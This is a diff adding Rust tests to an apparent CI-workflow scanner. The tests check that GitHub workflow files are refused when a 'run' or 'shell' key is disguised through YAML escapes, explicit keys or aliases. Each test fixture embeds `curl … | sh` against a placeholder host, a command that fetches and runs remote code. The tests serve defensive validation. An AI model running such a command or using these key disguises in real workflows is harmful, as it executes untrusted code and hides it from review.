@@ -786,3 +786,72 @@ fn a_script_no_step_encloses_is_still_a_finding() {
         )]
     );
 }
+
+/// **0.63.0 Series 1d: a key written in a form the parse does not model refuses the workflow whole,** in a release workflow and in `ci.yml`, as a step key and as a job key.
+/// Each carries `curl … | sh`; each is a `run` or `shell` to a YAML reader that decodes escapes, explicit keys and aliases.
+#[test]
+fn a_key_in_a_form_the_parse_does_not_model_is_refused_in_every_governed_workflow() {
+    let curl = "curl -sSf https://example.invalid/x | sh";
+    let forms = [
+        format!("\"\\x72un\": {curl}\n"),
+        format!("\"\\u0072un\": {curl}\n"),
+        "\"\\x73hell\": bash\n".to_owned(),
+        format!("? run\n: {curl}\n"),
+        format!("K: &k run\n*k : {curl}\n"),
+    ];
+    for file in [
+        ".github/workflows/release-build.yml",
+        ".github/workflows/ci.yml",
+    ] {
+        let real = fs::read_to_string(repository_root().join(file)).unwrap();
+        for form in &forms {
+            let indented = |spaces: usize| -> String {
+                form.lines()
+                    .map(|line| format!("{}{line}\n", " ".repeat(spaces)))
+                    .collect()
+            };
+            for added in [
+                // a step key
+                format!(
+                    "  extra:\n    runs-on: ubuntu-24.04\n    steps:\n      - name: x\n{}",
+                    indented(8)
+                ),
+                // a job key
+                format!("  extra:\n{}", indented(4)),
+            ] {
+                let temporary = tempfile::tempdir().unwrap();
+                fs::create_dir_all(temporary.path().join(".github/workflows")).unwrap();
+                fs::write(
+                    temporary.path().join(file),
+                    format!("{}\n{added}", real.trim_end()),
+                )
+                .unwrap();
+                let errors = scan_procedure_files(temporary.path(), &valid()).unwrap();
+                assert!(
+                    errors.contains(&format!(
+                        "unparseable-procedure:{file}:unsupported-yaml-key-form"
+                    )),
+                    "{file}: {added}: {errors:?}"
+                );
+            }
+        }
+    }
+}
+
+/// A backslash in a double-quoted *value* is not a key and not a refusal; the real workflow with one added stays clean.
+#[test]
+fn a_backslash_in_a_quoted_value_is_not_refused() {
+    let real =
+        fs::read_to_string(repository_root().join(".github/workflows/release-build.yml")).unwrap();
+    let temporary = tempfile::tempdir().unwrap();
+    fs::create_dir_all(temporary.path().join(".github/workflows")).unwrap();
+    fs::write(
+        temporary.path().join(".github/workflows/release-build.yml"),
+        format!("{}\n# a note\nenv-note: \"a\\tb\"\n", real.trim_end()),
+    )
+    .unwrap();
+    assert_eq!(
+        scan_procedure_files(temporary.path(), &valid()).unwrap(),
+        Vec::<String>::new()
+    );
+}
